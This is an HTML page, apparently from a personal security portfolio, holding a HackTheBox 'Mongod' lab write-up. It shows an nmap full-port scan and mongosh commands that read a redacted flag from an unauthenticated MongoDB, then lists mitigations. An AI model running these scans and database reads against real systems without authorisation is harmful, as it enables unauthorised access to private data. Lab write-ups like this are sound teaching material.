@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Mongod">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Very Easy">
+    <meta name="machine-date" content="2025-07-27">
+    <meta name="machine-tags" content="nmap, mongodb, mongosh, unauthenticated">
+    <meta name="machine-description" content="Starting Point Tier 0. MongoDB on 27017 with access control disabled, flag in a sensitive_information database.">
+    <title>exo-exe // Mongod</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Mongod</h1>
+                    <p class="post-subtitle">An open MongoDB instance with no access control</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 27th July 2025</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-veryeasy">Very Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, mongodb, mongosh, unauthenticated</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>A full port scan found MongoDB 3.6.8 on 27017. Access control was not enabled, so <code>mongosh</code> could connect, list the databases and read the flag from <code>sensitive_information</code>.</p>
+                    <h2>Enumeration</h2>
+                    <p>We can use NMAP to scan the network:</p>
+                    <pre><code>nmap -p- --min-rate=1000 -sV 10.129.228.30
+</code></pre>
+                    <p>The writeup recommends a different NMAP scan for this and explains the arguments used in this case:</p>
+                    <pre><code>-p- : This flag scans for all TCP ports ranging from 0-65535
+-sV : Attempts to determine the version of the service running on a port
+--min-rate : This is used to specify the minimum number of packets that Nmap should send per second; it speeds up the scan as the number goes higher
+</code></pre>
+                    <p>Network Scan Results:</p>
+                    <pre><code>Starting Nmap 7.95 ( https://nmap.org ) at 2025-07-27 16:15 BST
+Nmap scan report for 10.129.228.30
+Host is up (0.085s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT      STATE SERVICE VERSION
+22/tcp    open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.5 (Ubuntu Linux; protocol 2.0)
+27017/tcp open  mongodb MongoDB 3.6.8
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 56.95 seconds
+</code></pre>
+                    <p>We can see there are two services running on the target. We can safely assume that we are meant to be targeting Port 27017 as the box is called Mongod but we may need to use SSH later on potentially.</p>
+                    <h2>Foothold</h2>
+                    <p>After installing Mongosh which we will be using to connect to the service we enter the following command which grants us access to the database as there is no kind of authentication:</p>
+                    <pre><code>./mongosh mongodb://10.129.228.30:27017
+Current Mongosh Log ID: 688643bb61e1beaa2ffe6910
+Connecting to:          mongodb://10.129.228.30:27017/?directConnection=true&amp;appName=mongosh+2.3.2
+Using MongoDB:          3.6.8
+Using Mongosh:          2.3.2
+mongosh 2.5.6 is available for download: https://www.mongodb.com/try/download/shell
+
+For mongosh info see: https://www.mongodb.com/docs/mongodb-shell/
+
+
+To help improve our products, anonymous usage data is collected and sent to MongoDB periodically (https://www.mongodb.com/legal/privacy-policy).
+You can opt-out by running the disableTelemetry() command.
+
+------
+   The server generated these startup warnings when booting
+   2025-07-27T15:14:46.781+0000:
+   2025-07-27T15:14:46.781+0000: ** WARNING: Using the XFS filesystem is strongly recommended with the WiredTiger storage engine
+   2025-07-27T15:14:46.781+0000: **          See http://dochub.mongodb.org/core/prodnotes-filesystem
+   2025-07-27T15:14:48.466+0000:
+   2025-07-27T15:14:48.466+0000: ** WARNING: Access control is not enabled for the database.
+   2025-07-27T15:14:48.466+0000: **          Read and write access to data and configuration is unrestricted.
+   2025-07-27T15:14:48.466+0000:
+------
+
+test&gt;
+</code></pre>
+                    <p>We then use the following command to display all of the databases running on the process:</p>
+                    <pre><code>test&gt; show dbs;
+admin                  32.00 KiB
+config                 72.00 KiB
+local                  72.00 KiB
+sensitive_information  32.00 KiB
+users                  32.00 KiB
+</code></pre>
+                    <p>There's a couple of different interesting options here to explore. We view this by entering:</p>
+                    <pre><code>test&gt; use sensitive_information
+switched to db sensitive_information
+sensitive_information&gt;
+</code></pre>
+                    <p>And following up with:</p>
+                    <pre><code>sensitive_information&gt; show collections;
+flag
+</code></pre>
+                    <p>If we wish to see the contents of the flag we need to enter the following command to view it:</p>
+                    <pre><code>sensitive_information&gt; db.flag.find();
+[
+  {
+    _id: ObjectId('630e3dbcb82540ebbd1748c5'),
+    flag: '[flag redacted]'
+  }
+]
+</code></pre>
+                    <h2>Flags</h2>
+                    <p>Flag captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>An exposed database with no authentication. Once connected, it was a case of listing databases, switching to the interesting one and reading the collection.</p>
+                    <ul>
+                        <li>Enable MongoDB access control and create users with least-privilege roles.</li>
+                        <li>Bind MongoDB to localhost or a private interface and firewall port 27017.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
